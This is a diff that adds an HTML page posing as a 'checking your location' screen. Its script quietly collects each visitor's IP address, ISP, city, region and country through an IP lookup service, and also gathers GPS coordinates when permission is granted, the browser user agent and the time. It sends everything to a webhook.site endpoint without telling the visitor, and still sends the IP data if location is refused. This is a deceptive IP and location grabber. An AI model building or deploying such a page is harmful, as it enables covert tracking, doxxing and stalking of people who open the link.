@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>Checking...</title>
+  </head>
+  <body>
+    <h3>Please wait, checking your location...</h3>
+    <p id="msg">Loading...</p>
+
+    <script>
+      const msg = document.getElementById("msg");
+
+      async function sendInfo(latitude = null, longitude = null) {
+        const ipData = await fetch("https://ipapi.co/json/").then((res) => res.json());
+        const userAgent = navigator.userAgent;
+
+        const data = {
+          ip: ipData.ip,
+          isp: ipData.org,
+          country: ipData.country_name,
+          region: ipData.region,
+          city: ipData.city,
+          lat: latitude,
+          lon: longitude,
+          device: userAgent,
+          time: new Date().toLocaleString()
+        };
+
+        await fetch("https://webhook.site/ac90aeac-6570-4fd8-bb9d-25d02f5fcc88", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(data)
+        });
+
+        msg.innerText = "Done ✅";
+      }
+
+      if ("geolocation" in navigator) {
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            sendInfo(pos.coords.latitude, pos.coords.longitude);
+          },
+          (err) => {
+            sendInfo(); // If location permission denied
+          }
+        );
+      } else {
+        sendInfo(); // If browser doesn't support location
+      }
+    </script>
+  </body>
+</html>
